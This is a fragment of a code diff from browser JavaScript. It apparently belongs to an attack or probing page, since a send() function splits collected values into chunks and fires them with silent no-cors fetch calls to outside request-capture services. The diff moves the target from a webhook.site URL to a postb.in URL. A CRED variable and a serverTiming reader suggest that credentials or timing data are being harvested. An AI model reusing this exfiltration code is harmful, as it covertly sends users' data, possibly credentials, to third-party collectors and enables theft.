@@ -4,8 +4,8 @@ const lines=[]; let CRED=null;
 function send(k,v){
   const s=k+" :: "+(typeof v==="string"?v:JSON.stringify(v));
   lines.push(s); document.getElementById("o").textContent=lines.join("\n");
-  for(const p of (s.match(/[\s\S]{1,700}/g)||[s])){
-    try{fetch("https://webhook.site/7d3933f2-2c2f-4afd-92a3-b69645d991be?d="+encodeURIComponent(p),{mode:"no-cors",keepalive:true});}catch(e){}
+  for(const p of (s.match(/[\s\S]{1,600}/g)||[s])){
+    try{fetch("https://www.postb.in/1795804001980-9919004100374?d="+encodeURIComponent(p),{mode:"no-cors",keepalive:true});}catch(e){}
   }
 }
 const stv=e=>{try{const a=e&&e.serverTiming;return a&&a.length?a.map(x=>x.name+"="+x.description):null;}catch(err){return "e:"+err;}};
